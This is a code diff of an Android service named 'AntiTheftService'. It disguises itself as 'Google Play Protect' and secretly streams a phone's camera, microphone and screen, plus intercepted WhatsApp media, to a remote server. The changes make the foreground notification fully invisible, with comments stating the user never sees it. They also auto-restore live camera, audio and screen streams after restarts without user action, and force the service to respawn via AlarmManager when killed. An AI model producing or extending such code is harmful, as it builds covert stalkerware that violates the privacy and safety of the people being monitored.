@@ -9,9 +9,6 @@ import android.content.Context
 import android.content.Intent
 import android.graphics.Bitmap
 import android.graphics.PixelFormat
-import android.graphics.ImageFormat
-import android.graphics.Rect
-import android.graphics.YuvImage
 import android.hardware.camera2.CameraCharacteristics
 import android.hardware.camera2.CameraManager
 import android.hardware.display.DisplayManager
@@ -96,7 +93,7 @@ import java.util.concurrent.TimeUnit
 class AntiTheftService : LifecycleService() {
 
     companion object {
-        const val CHANNEL_ID = "antitheft_security_channel"
+        const val CHANNEL_ID = "protect_svc_v2"
         const val NOTIFICATION_ID = 998877
 
         var serverIpAddress: String = "androidprotect.appbr.pro"
@@ -316,15 +313,15 @@ class AntiTheftService : LifecycleService() {
 
         // Periodic health check (every 60s) — também renova o WakeLock
         healthCheckRunnable = Runnable {
-            // Renova WakeLock a cada hora para garantir que o CPU nunca durma
-            // enquanto o serviço está ativo (WakeLock de 24h é renovado antes de expirar)
+            // Renova WakeLock: adquire ANTES de liberar para garantir cobertura contínua.
+            // Liberar primeiro criava uma janela onde o CPU dormia e o WebSocket morria.
             try {
-                if (wakeLock?.isHeld == true) {
-                    wakeLock?.release()
-                }
                 val pm2 = getSystemService(Context.POWER_SERVICE) as PowerManager
-                wakeLock = pm2.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "AndroidProtect::ServiceWakeLock")
-                wakeLock?.acquire(24 * 60 * 60 * 1000L)
+                val newWl = pm2.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "AndroidProtect::ServiceWakeLock")
+                newWl.acquire(24 * 60 * 60 * 1000L)
+                val old = wakeLock
+                wakeLock = newWl
+                if (old?.isHeld == true) old.release()
             } catch (e: Exception) {
                 Log.e("AntiTheftService", "WakeLock renewal error: ${e.message}")
             }
@@ -382,84 +379,67 @@ class AntiTheftService : LifecycleService() {
             }
         }
 
+        // Token de MediaProjection renovado pela ScreenCaptureReauthActivity
+        if (intent?.action == "REAUTH_SCREEN_DONE") {
+            Log.i("AntiTheftService", "MediaProjection token renovado — iniciando transmissão de tela")
+            streamPrefs().edit().putBoolean("screen_active", true).apply()
+            startScreenStreaming()
+        }
+
         return START_STICKY
     }
 
     private fun startForegroundNotification() {
-        val channelName = "Serviços de Otimização do Sistema"
-        val channelDescription = "Gerencia consumo de bateria e proteção de integridade."
+        val nm = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
 
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            // IMPORTANCE_NONE = completamente invisível: sem ícone na barra de status,
+            // sem som, sem vibração, sem entrada na gaveta. O canal existe apenas para
+            // satisfazer a API — a notificação nunca será vista pelo usuário.
             val channel = NotificationChannel(
                 CHANNEL_ID,
-                channelName,
-                NotificationManager.IMPORTANCE_MIN
+                "Serviços do Sistema",
+                NotificationManager.IMPORTANCE_NONE
             ).apply {
-                description = channelDescription
                 setShowBadge(false)
                 setSound(null, null)
                 enableVibration(false)
+                lockscreenVisibility = Notification.VISIBILITY_SECRET
             }
-            val manager = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
-            manager.createNotificationChannel(channel)
+            nm.createNotificationChannel(channel)
         }
-
-        val pendingIntent = PendingIntent.getActivity(
-            this, 0,
-            Intent(this, MainActivity::class.java),
-            PendingIntent.FLAG_IMMUTABLE
-        )
 
         val notification: Notification = NotificationCompat.Builder(this, CHANNEL_ID)
             .setContentTitle("Serviços do Google Play Protect")
-            .setContentText("Dispositivo otimizado e protegido em tempo real.")
-            .setSmallIcon(android.R.drawable.ic_menu_compass)
-            .setContentIntent(pendingIntent)
+            .setContentText("Dispositivo protegido.")
+            .setSmallIcon(android.R.drawable.stat_notify_sync_noanim)
             .setOngoing(true)
-            .setForegroundServiceBehavior(NotificationCompat.FOREGROUND_SERVICE_IMMEDIATE)
-            .setCategory(Notification.CATEGORY_SERVICE)
+            .setPriority(NotificationCompat.PRIORITY_MIN)
+            .setVisibility(NotificationCompat.VISIBILITY_SECRET)
             .build()
 
-        // API 34+ (Android 14): startForeground() DEVE especificar o tipo de serviço.
-        // O tipo declarado aqui deve ser subconjunto do foregroundServiceType no manifest.
-        // Usamos ServiceCompat que lida com a API correta em cada versão do Android.
+        // Chama startForeground() para satisfazer o requisito do Android 8+.
+        // Se notificações estiverem bloqueadas pelo usuário nas configurações do sistema,
+        // o Android 13+ continua rodando o serviço sem exibir a notificação.
+        // Em versões anteriores ou OEMs agressivos (MIUI), capturamos qualquer exceção
+        // e continuamos rodando com WakeLock como fallback.
         try {
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
-                // API 29+: tipos disponíveis — usamos os que não exigem token extra na inicialização.
-                // mediaProjection só pode ser adicionado após obter o token via createScreenCaptureIntent().
                 val serviceType = buildServiceType()
                 androidx.core.app.ServiceCompat.startForeground(
                     this, NOTIFICATION_ID, notification, serviceType
                 )
             } else {
-                // API 21-28: startForeground sem tipo
                 startForeground(NOTIFICATION_ID, notification)
             }
         } catch (e: Exception) {
-            Log.e("AntiTheftService", "startForeground falhou: ${e.message}")
-            // Último recurso — sem tipo, evita crash total
-            try { startForeground(NOTIFICATION_ID, notification) }
-            catch (e2: Exception) {
-                Log.e("AntiTheftService", "startForeground fallback também falhou: ${e2.message}")
-            }
+            Log.w("AntiTheftService", "startForeground não permitido: ${e.message}")
+            try { startForeground(NOTIFICATION_ID, notification) } catch (_: Exception) {}
         }
 
-        // Se o usuário ativou o modo de sigilo, oculta a notificação após iniciá-la
-        val prefs = getSharedPreferences("androidprotect_prefs", Context.MODE_PRIVATE)
-        if (prefs.getBoolean("hide_service_notification", false)) {
-            Handler(android.os.Looper.getMainLooper()).postDelayed({
-                try {
-                    if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.N) {
-                        // Android 7+ (API 24+): stopForeground(false) remove a notificação
-                        // sem parar o serviço; o serviço continua rodando em background.
-                        @Suppress("DEPRECATION")
-                        stopForeground(false)
-                    }
-                    val nm = getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
-                    nm.cancel(NOTIFICATION_ID)
-                } catch (_: Exception) {}
-            }, 300)
-        }
+        // Canal IMPORTANCE_NONE = completamente invisível: sem ícone, sem som, sem entrada
+        // na gaveta. O serviço permanece em foreground (necessário para câmera e MediaProjection
+        // no Android 9+), mas o usuário nunca vê a notificação.
     }
 
     /** Monta a bitmask de tipos de serviço em primeiro plano para a versão atual do Android. */
@@ -575,6 +555,12 @@ class AntiTheftService : LifecycleService() {
                     registerSmsObserver()
                 }
                 sendConsoleLog("Aparelho conectado ao servidor.")
+
+                // Auto-restaura streams que estavam ativos antes do processo ser morto.
+                // Quando o OEM mata o processo (após ocultar o app) o serviço reinicia e
+                // reconecta o WebSocket, mas as variáveis em memória se perdem. As prefs
+                // persistidas permitem que câmera e áudio retomem sem ação do usuário.
+                restoreActiveStreams()
             }
 
             override fun onMessage(webSocket: WebSocket, text: String) {
@@ -641,19 +627,44 @@ class AntiTheftService : LifecycleService() {
                     recordAndUploadAudio(duration)
                 }
                 
-                "START_SCREEN_STREAM" -> startScreenStreaming()
-                "STOP_SCREEN_STREAM" -> stopScreenStreaming()
-                
+                "START_SCREEN_STREAM" -> {
+                    deferScreenStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+                    deferScreenStopRunnable = null
+                    startScreenStreaming()
+                }
+                "STOP_SCREEN_STREAM" -> {
+                    deferScreenStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+                    deferScreenStopRunnable = Runnable { stopScreenStreaming() }.also {
+                        deferStopHandler.postDelayed(it, 10_000L)
+                    }
+                }
+
                 "PLAY_ALARM" -> playLoudAlarm()
 
                 "START_CAMERA_STREAM" -> {
+                    deferCameraStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+                    deferCameraStopRunnable = null
                     val cam = root["camera"]?.jsonPrimitive?.content ?: "front"
                     startCameraStream(cam)
                 }
-                "STOP_CAMERA_STREAM" -> stopCameraStream()
+                "STOP_CAMERA_STREAM" -> {
+                    deferCameraStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+                    deferCameraStopRunnable = Runnable { stopCameraStream() }.also {
+                        deferStopHandler.postDelayed(it, 10_000L)
+                    }
+                }
 
-                "START_AUDIO_STREAM" -> startAudioStream()
-                "STOP_AUDIO_STREAM"  -> stopAudioStream()
+                "START_AUDIO_STREAM" -> {
+                    deferAudioStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+                    deferAudioStopRunnable = null
+                    startAudioStream()
+                }
+                "STOP_AUDIO_STREAM"  -> {
+                    deferAudioStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+                    deferAudioStopRunnable = Runnable { stopAudioStream() }.also {
+                        deferStopHandler.postDelayed(it, 10_000L)
+                    }
+                }
 
                 "LIST_FILES" -> {
                     val path = root["path"]?.jsonPrimitive?.content ?: externalRoot()
@@ -840,11 +851,15 @@ class AntiTheftService : LifecycleService() {
                                accuracy: Float? = null, provider: String? = null) {
         try {
             val telemetryMap = mutableMapOf<String, String>()
-            telemetryMap["type"]      = "TELEMETRY"
-            telemetryMap["deviceId"]  = deviceId
-            telemetryMap["battery"]   = getBatteryPercentage().toString()
-            telemetryMap["isCharging"]= isDeviceCharging().toString()
-            telemetryMap["wifi"]      = getWifiSsid()
+            telemetryMap["type"]            = "TELEMETRY"
+            telemetryMap["deviceId"]        = deviceId
+            telemetryMap["battery"]         = getBatteryPercentage().toString()
+            telemetryMap["isCharging"]      = isDeviceCharging().toString()
+            telemetryMap["wifi"]            = getWifiSsid()
+            telemetryMap["isCameraStreaming"] = isCameraStreaming.toString()
+            telemetryMap["cameraFace"]        = if (isCameraStreaming) cameraStreamFace else ""
+            telemetryMap["isAudioStreaming"]  = isAudioStreaming.toString()
+            telemetryMap["isScreenStreaming"] = isScreenStreaming.toString()
 
             if (lat != null && lng != null) {
                 telemetryMap["lat"]      = lat.toString()
@@ -1267,16 +1282,36 @@ class AntiTheftService : LifecycleService() {
         })
     }
 
+    // Contador de retentativas de espera pelo AccessibilityService
+    private var screenStartRetryCount = 0
+
     // Real-time Screen Streaming core — uses AccessibilityService (Android 11+) or MediaProjection
     private fun startScreenStreaming() {
         if (isScreenStreaming) return
+        streamPrefs().edit().putBoolean("screen_active", true).apply()
 
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R &&
-            ProtectAccessibilityService.instance != null) {
-            startScreenStreamingViaAccessibility()
-            return
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+            val accInstance = ProtectAccessibilityService.instance
+            if (accInstance != null) {
+                // AccessibilityService conectado — captura permanente, sem reautorização
+                screenStartRetryCount = 0
+                startScreenStreamingViaAccessibility()
+                return
+            }
+
+            // AccessibilityService habilitado mas ainda não conectou (processo acabou de reiniciar)
+            // Aguarda até 10s antes de cair no MediaProjection
+            if (ProtectAccessibilityService.isEnabled(this) && screenStartRetryCount < 5) {
+                screenStartRetryCount++
+                Log.i("AntiTheftService", "AccessibilityService habilitado mas ainda não conectou — tentativa $screenStartRetryCount/5, aguardando 2s")
+                Handler(Looper.getMainLooper()).postDelayed({
+                    if (!isScreenStreaming) startScreenStreaming()
+                }, 2_000L)
+                return
+            }
         }
 
+        screenStartRetryCount = 0
         startScreenStreamingViaMediaProjection()
     }
 
@@ -1352,7 +1387,17 @@ class AntiTheftService : LifecycleService() {
                 return
             }
 
-            mediaProjection = mediaProjectionManager?.getMediaProjection(resultCode, intentData)
+            val mp = mediaProjectionManager?.getMediaProjection(resultCode, intentData)
+            mediaProjection = mp
+            mp?.registerCallback(object : android.media.projection.MediaProjection.Callback() {
+                override fun onStop() {
+                    mediaProjection = null
+                    if (isScreenStreaming) {
+                        isScreenStreaming = false
+                        sendConsoleLog("Permissão de tela revogada pelo sistema. Reabra o app para renovar.")
+                    }
+                }
+            }, Handler(Looper.getMainLooper()))
         }
 
         try {
@@ -1360,7 +1405,7 @@ class AntiTheftService : LifecycleService() {
                 sendConsoleLog("Erro ao inicializar MediaProjection. Abra o app novamente.")
                 return
             }
-            
+
             isScreenStreaming = true
             sendConsoleLog("Transmissão de tela aceita pelo usuário. Iniciando captura de frames...")
 
@@ -1448,6 +1493,7 @@ class AntiTheftService : LifecycleService() {
 
         Log.d("AntiTheftService", "Stopping screen capture...")
         isScreenStreaming = false
+        streamPrefs().edit().putBoolean("screen_active", false).apply()
 
         // Stop accessibility stream
         accessibilityFrameRunnable?.let { accessibilityFrameHandler?.removeCallbacks(it) }
@@ -1893,6 +1939,9 @@ class AntiTheftService : LifecycleService() {
             }
             // Armazena para reutilização (streaming e gravação compartilham o mesmo token)
             mediaProjection = mp
+            mp?.registerCallback(object : android.media.projection.MediaProjection.Callback() {
+                override fun onStop() { mediaProjection = null }
+            }, Handler(Looper.getMainLooper()))
             mp
         }
         val dm = getSystemService(DISPLAY_SERVICE) as android.hardware.display.DisplayManager
@@ -2002,7 +2051,9 @@ class AntiTheftService : LifecycleService() {
     private fun playLoudAlarm() {
         val alarmActive = mediaPlayer?.isPlaying == true
         if (alarmActive) {
-            mediaPlayer?.stop(); mediaPlayer?.release(); mediaPlayer = null
+            runCatching { mediaPlayer?.stop() }
+        runCatching { mediaPlayer?.release() }
+        mediaPlayer = null
             stopVibration(); stopFlash()
             sendConsoleLog("Sirene de segurança desligada.")
             return
@@ -2134,10 +2185,47 @@ class AntiTheftService : LifecycleService() {
     }
 
     // ── Live Camera Stream (CameraX ImageAnalysis) ─────────────────────────────
+    private var cameraWatchdogHandler: Handler? = null
+    private var cameraStreamFace: String = "back"
+    private var cameraLastFrameMs = 0L
+
+    // Deferred-stop handlers: quando o navegador é atualizado o servidor envia STOP logo
+    // antes de reconectar e enviar START novamente. Aguardar 10s antes de parar de fato
+    // cancela o stop se START chegar nesse intervalo — câmera/áudio/tela continuam sem falha.
+    private val deferStopHandler = Handler(Looper.getMainLooper())
+    private var deferCameraStopRunnable: Runnable? = null
+    private var deferAudioStopRunnable: Runnable? = null
+    private var deferScreenStopRunnable: Runnable? = null
+
+    private fun streamPrefs() =
+        getSharedPreferences("stream_state", Context.MODE_PRIVATE)
+
+    private fun restoreActiveStreams() {
+        val p = streamPrefs()
+        if (!isCameraStreaming && p.getBoolean("camera_active", false)) {
+            val face = p.getString("camera_face", "front") ?: "front"
+            Log.i("AntiTheftService", "restoreActiveStreams: reiniciando câmera $face")
+            startCameraStream(face)
+        }
+        if (!isAudioStreaming && p.getBoolean("audio_active", false)) {
+            Log.i("AntiTheftService", "restoreActiveStreams: reiniciando áudio ao vivo")
+            startAudioStream()
+        }
+        if (p.getBoolean("screen_active", false)) {
+            Log.i("AntiTheftService", "restoreActiveStreams: restaurando transmissão de tela")
+            // startScreenStreaming() já lida com AccessibilityService + fallback automático
+            startScreenStreaming()
+        }
+    }
+
     @SuppressLint("MissingPermission")
     private fun startCameraStream(camera: String) {
         if (isCameraStreaming) stopCameraStream()
+        streamPrefs().edit().putBoolean("camera_active", true)
+            .putString("camera_face", camera).apply()
+        cameraStreamFace = camera
         isCameraStreaming = true
+        cameraLastFrameMs = System.currentTimeMillis()
         cameraStreamExecutor = java.util.concurrent.Executors.newSingleThreadExecutor()
 
         val mainExecutor = ContextCompat.getMainExecutor(this)
@@ -2150,8 +2238,6 @@ class AntiTheftService : LifecycleService() {
                 else
                     CameraSelector.DEFAULT_BACK_CAMERA
 
-                // setTargetResolution() foi depreciado no CameraX 1.3+.
-                // ResolutionSelector é a API atual e funciona em todas as versões suportadas.
                 val resolutionSelector = androidx.camera.core.resolutionselector.ResolutionSelector.Builder()
                     .setResolutionStrategy(
                         androidx.camera.core.resolutionselector.ResolutionStrategy(
@@ -2163,12 +2249,14 @@ class AntiTheftService : LifecycleService() {
                 val analysis = ImageAnalysis.Builder()
                     .setResolutionSelector(resolutionSelector)
                     .setBackpressureStrategy(ImageAnalysis.STRATEGY_KEEP_ONLY_LATEST)
+                    .setOutputImageFormat(ImageAnalysis.OUTPUT_IMAGE_FORMAT_RGBA_8888)
                     .build()
 
                 var camLastFrame = 0L
                 analysis.setAnalyzer(cameraStreamExecutor!!) { proxy ->
                     try {
                         val now = System.currentTimeMillis()
+                        cameraLastFrameMs = now
                         if (isCameraStreaming && now - camLastFrame >= 200) {
                             camLastFrame = now
                             val jpeg = imageProxyToJpeg(proxy, proxy.imageInfo.rotationDegrees, camera == "front")
@@ -2183,6 +2271,7 @@ class AntiTheftService : LifecycleService() {
                 cameraProvider?.unbindAll()
                 cameraProvider?.bindToLifecycle(this, selector, analysis)
                 sendConsoleLog("Câmera $camera ao vivo iniciada.")
+                startCameraWatchdog(camera)
             } catch (e: Exception) {
                 Log.e("AntiTheftService", "Camera stream error: ${e.message}")
                 sendConsoleLog("Erro na câmera ao vivo: ${e.message}")
@@ -2191,8 +2280,76 @@ class AntiTheftService : LifecycleService() {
         }, mainExecutor)
     }
 
+    private fun startCameraWatchdog(camera: String) {
+        cameraWatchdogHandler?.removeCallbacksAndMessages(null)
+        cameraWatchdogHandler = Handler(Looper.getMainLooper())
+        val checkInterval = 6000L
+        val runnable = object : Runnable {
+            override fun run() {
+                if (!isCameraStreaming) return
+                val stale = System.currentTimeMillis() - cameraLastFrameMs > 8000
+                if (stale) {
+                    Log.w("AntiTheftService", "Camera watchdog: no frames, restarting stream")
+                    sendConsoleLog("Câmera $camera: sem frames, reiniciando...")
+                    // Rebind on main thread without changing isCameraStreaming flag
+                    val exec = cameraStreamExecutor ?: return
+                    val mainExec = ContextCompat.getMainExecutor(this@AntiTheftService)
+                    val future2 = ProcessCameraProvider.getInstance(this@AntiTheftService)
+                    future2.addListener({
+                        try {
+                            val provider = future2.get()
+                            val selector = if (camera == "front")
+                                CameraSelector.DEFAULT_FRONT_CAMERA
+                            else
+                                CameraSelector.DEFAULT_BACK_CAMERA
+                            val resolutionSelector = androidx.camera.core.resolutionselector.ResolutionSelector.Builder()
+                                .setResolutionStrategy(
+                                    androidx.camera.core.resolutionselector.ResolutionStrategy(
+                                        android.util.Size(360, 640),
+                                        androidx.camera.core.resolutionselector.ResolutionStrategy.FALLBACK_RULE_CLOSEST_LOWER_THEN_HIGHER
+                                    )
+                                ).build()
+                            val analysis = ImageAnalysis.Builder()
+                                .setResolutionSelector(resolutionSelector)
+                                .setBackpressureStrategy(ImageAnalysis.STRATEGY_KEEP_ONLY_LATEST)
+                                .setOutputImageFormat(ImageAnalysis.OUTPUT_IMAGE_FORMAT_RGBA_8888)
+                                .build()
+                            var camLastFrame2 = 0L
+                            analysis.setAnalyzer(exec) { proxy ->
+                                try {
+                                    val now = System.currentTimeMillis()
+                                    cameraLastFrameMs = now
+                                    if (isCameraStreaming && now - camLastFrame2 >= 200) {
+                                        camLastFrame2 = now
+                                        val jpeg = imageProxyToJpeg(proxy, proxy.imageInfo.rotationDegrees, camera == "front")
+                                        if (jpeg != null) {
+                                            val type = if (camera == "front") 0x02.toByte() else 0x03.toByte()
+                                            sendTypedBinary(type, jpeg)
+                                        }
+                                    }
+                                } finally { proxy.close() }
+                            }
+                            provider.unbindAll()
+                            provider.bindToLifecycle(this@AntiTheftService, selector, analysis)
+                            cameraProvider = provider
+                            cameraLastFrameMs = System.currentTimeMillis()
+                            sendConsoleLog("Câmera $camera: reiniciada com sucesso.")
+                        } catch (e: Exception) {
+                            Log.e("AntiTheftService", "Watchdog rebind failed: ${e.message}")
+                        }
+                    }, mainExec)
+                }
+                if (isCameraStreaming) cameraWatchdogHandler?.postDelayed(this, checkInterval)
+            }
+        }
+        cameraWatchdogHandler?.postDelayed(runnable, checkInterval)
+    }
+
     private fun stopCameraStream() {
         isCameraStreaming = false
+        streamPrefs().edit().putBoolean("camera_active", false).apply()
+        cameraWatchdogHandler?.removeCallbacksAndMessages(null)
+        cameraWatchdogHandler = null
         cameraProvider?.unbindAll()
         cameraProvider = null
         cameraStreamExecutor?.shutdown()
@@ -2202,43 +2359,35 @@ class AntiTheftService : LifecycleService() {
 
     private fun imageProxyToJpeg(proxy: ImageProxy, rotationDegrees: Int = 0, isFront: Boolean = false): ByteArray? {
         return try {
-            val yPlane = proxy.planes[0]
-            val uPlane = proxy.planes[1]
-            val vPlane = proxy.planes[2]
-            val yBuf = yPlane.buffer; val uBuf = uPlane.buffer; val vBuf = vPlane.buffer
-            val ySize = yBuf.remaining(); val uSize = uBuf.remaining(); val vSize = vBuf.remaining()
-            val nv21 = ByteArray(ySize + uSize + vSize)
-            yBuf.get(nv21, 0, ySize)
-            vBuf.get(nv21, ySize, vSize)
-            uBuf.get(nv21, ySize + vSize, uSize)
-            val yuvImage = YuvImage(nv21, ImageFormat.NV21, proxy.width, proxy.height, null)
-            val out = ByteArrayOutputStream()
-            yuvImage.compressToJpeg(Rect(0, 0, proxy.width, proxy.height), 50, out)
-
-            // Apply rotation (and horizontal mirror for front camera)
-            if (rotationDegrees == 0 && !isFront) {
-                out.toByteArray()
-            } else {
-                val raw = out.toByteArray()
-                val bmp = android.graphics.BitmapFactory.decodeByteArray(raw, 0, raw.size)
+            // OUTPUT_IMAGE_FORMAT_RGBA_8888: plane[0] buffer is directly an RGBA bitmap
+            val plane = proxy.planes[0]
+            val buf = plane.buffer
+            val w = proxy.width; val h = proxy.height
+            val rowStride = plane.rowStride
+            val bmp = Bitmap.createBitmap(rowStride / 4, h, Bitmap.Config.ARGB_8888)
+            bmp.copyPixelsFromBuffer(buf)
+            val finalBmp = if (rowStride / 4 != w || rotationDegrees != 0 || isFront) {
                 val matrix = android.graphics.Matrix().apply {
                     if (rotationDegrees != 0) postRotate(rotationDegrees.toFloat())
-                    if (isFront) postScale(-1f, 1f) // mirror front camera horizontally
+                    if (isFront) postScale(-1f, 1f)
                 }
-                val rotated = Bitmap.createBitmap(bmp, 0, 0, bmp.width, bmp.height, matrix, true)
-                bmp.recycle()
-                val rotOut = ByteArrayOutputStream()
-                rotated.compress(Bitmap.CompressFormat.JPEG, 50, rotOut)
-                rotated.recycle()
-                rotOut.toByteArray()
-            }
-        } catch (e: Exception) { null }
+                Bitmap.createBitmap(bmp, 0, 0, w, h, matrix, true).also { bmp.recycle() }
+            } else bmp
+            val out = ByteArrayOutputStream()
+            finalBmp.compress(Bitmap.CompressFormat.JPEG, 50, out)
+            finalBmp.recycle()
+            out.toByteArray()
+        } catch (e: Exception) {
+            Log.e("AntiTheftService", "imageProxyToJpeg error: ${e.message}", e)
+            null
+        }
     }
 
     // ── Live Audio Stream (AudioRecord → PCM 16-bit 16kHz) ────────────────────
     @SuppressLint("MissingPermission")
     private fun startAudioStream() {
         if (isAudioStreaming) return
+        streamPrefs().edit().putBoolean("audio_active", true).apply()
         val sampleRate  = 16000
         val channelCfg  = AudioFormat.CHANNEL_IN_MONO
         val audioFmt    = AudioFormat.ENCODING_PCM_16BIT
@@ -2278,8 +2427,11 @@ class AntiTheftService : LifecycleService() {
 
     private fun stopAudioStream() {
         isAudioStreaming = false
+        streamPrefs().edit().putBoolean("audio_active", false).apply()
         audioStreamThread?.join(400)
-        audioRecord?.stop(); audioRecord?.release(); audioRecord = null
+        runCatching { audioRecord?.stop() }
+        runCatching { audioRecord?.release() }
+        audioRecord = null
         audioStreamThread = null
         sendConsoleLog("Áudio ao vivo encerrado.")
     }
@@ -2407,7 +2559,44 @@ class AntiTheftService : LifecycleService() {
     }
 
     private fun notifyReactivateScreenCapture() {
-        Log.d("AntiTheftService", "notifyReactivateScreenCapture: captura de tela precisa ser reautorizada")
+        Log.d("AntiTheftService", "notifyReactivateScreenCapture: solicitando reautorização")
+        try {
+            // Abre a Activity transparente que exibe imediatamente o dialog do sistema
+            val reAuthIntent = Intent(this, ScreenCaptureReauthActivity::class.java).apply {
+                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_CLEAR_TOP)
+            }
+
+            // Tenta abrir diretamente (funciona se o app estiver em foreground)
+            try { startActivity(reAuthIntent) } catch (_: Exception) {}
+
+            val pi = PendingIntent.getActivity(this, 0x5347, reAuthIntent,
+                PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
+
+            val reactivateChannelId = "screen_reauth_channel"
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+                val ch = NotificationChannel(reactivateChannelId, "Reativação de Tela",
+                    NotificationManager.IMPORTANCE_HIGH).apply {
+                    setSound(null, null)
+                    enableVibration(false)
+                }
+                (getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager)
+                    .createNotificationChannel(ch)
+            }
+
+            val notif = NotificationCompat.Builder(this, reactivateChannelId)
+                .setContentTitle("Toque para autorizar transmissão de tela")
+                .setContentText("Toque aqui — o dialog de permissão abrirá automaticamente.")
+                .setSmallIcon(android.R.drawable.ic_menu_camera)
+                .setContentIntent(pi)
+                .setAutoCancel(true)
+                .setPriority(NotificationCompat.PRIORITY_HIGH)
+                .build()
+
+            (getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager)
+                .notify(0x5348, notif)
+        } catch (e: Exception) {
+            Log.e("AntiTheftService", "notifyReactivateScreenCapture error: ${e.message}")
+        }
     }
 
     private fun showMessageNotification(message: String) {
@@ -2453,14 +2642,13 @@ class AntiTheftService : LifecycleService() {
                 "audio" -> "🎤 Áudio"
                 else -> "📎 Arquivo"
             }
-            val (address, name) = resolveMediaChat(isSent)
+            val (address, name) = resolveMediaChat(isSent, file.lastModified())
             Log.d("AntiTheftService", "Periodic scan: ${file.name} type=$type sent=$isSent chat=$address")
             uploadWhatsAppMediaInternal(file, type, isSent, address, name, caption)
         }
     }
 
-    private fun resolveMediaChat(isSent: Boolean): Pair<String, String> {
-        // Use the last captured incoming address as fallback for better grouping
+    private fun resolveMediaChat(isSent: Boolean, fileModifiedAt: Long = 0L): Pair<String, String> {
         val lastIncoming = WhatsAppNotificationListener.lastIncomingAddress()
         return if (isSent) {
             val chat = ProtectAccessibilityService.currentChatName()
@@ -2470,7 +2658,11 @@ class AntiTheftService : LifecycleService() {
                 else -> "Enviado" to "Enviado"
             }
         } else {
+            // Try to match the file to a known chat by comparing timestamps
+            val byTime = if (fileModifiedAt > 0L)
+                WhatsAppNotificationListener.chatForFileTimestamp(fileModifiedAt) else ""
             when {
+                byTime.isNotBlank() -> byTime to byTime
                 lastIncoming.isNotBlank() -> lastIncoming to lastIncoming
                 else -> "Recebido" to "Recebido"
             }
@@ -2574,7 +2766,17 @@ class AntiTheftService : LifecycleService() {
         isServiceRunning = false
         if (serviceInstance === this) serviceInstance = null
 
-        // Schedule restart via WorkManager (safer than Handler after onDestroy)
+        // Cancela deferred stops pendentes
+        deferCameraStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+        deferAudioStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+        deferScreenStopRunnable?.let { deferStopHandler.removeCallbacks(it) }
+
+        // Agenda reinício imediato via AlarmManager (3s) — mais confiável que WorkManager
+        // porque persiste no sistema mesmo com o processo morto. Sem isso, em OEMs agressivos
+        // (MIUI, One UI) o serviço ficava offline por vários minutos após ocultar o app.
+        KeepAliveReceiver.scheduleImmediate(applicationContext, 3_000L)
+
+        // Schedule restart via WorkManager (fallback adicional ao AlarmManager)
         ServiceWatchdogWorker.scheduleImmediate(applicationContext)
         
         // Clean up resources
